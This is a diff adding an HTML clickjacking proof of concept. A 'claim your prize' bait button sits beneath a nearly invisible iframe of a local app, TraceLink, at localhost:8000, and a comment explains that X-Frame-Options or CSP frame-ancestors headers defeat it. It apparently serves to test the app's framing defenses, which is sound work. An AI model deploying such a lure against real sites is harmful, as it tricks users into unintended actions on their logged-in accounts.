@@ -1,0 +1,21 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Win a free prize!</title>
+  <style>
+    body { font-family: sans-serif; }
+    #bait { position: absolute; top: 120px; left: 40px; font-size: 24px; }
+    /* The victim site is loaded on top, nearly invisible. Change opacity to 1 to see it. */
+    iframe { position: absolute; top: 0; left: 0; width: 900px; height: 600px; opacity: 0.05; z-index: 10; }
+  </style>
+</head>
+<body>
+  <h1>Congratulations!</h1>
+  <button id="bait">Click here to claim your prize</button>
+
+  <!-- If TraceLink sends X-Frame-Options: DENY / CSP frame-ancestors 'none',
+       this iframe stays EMPTY and the attack fails. -->
+  <iframe src="http://localhost:8000/"></iframe>
+</body>
+</html>
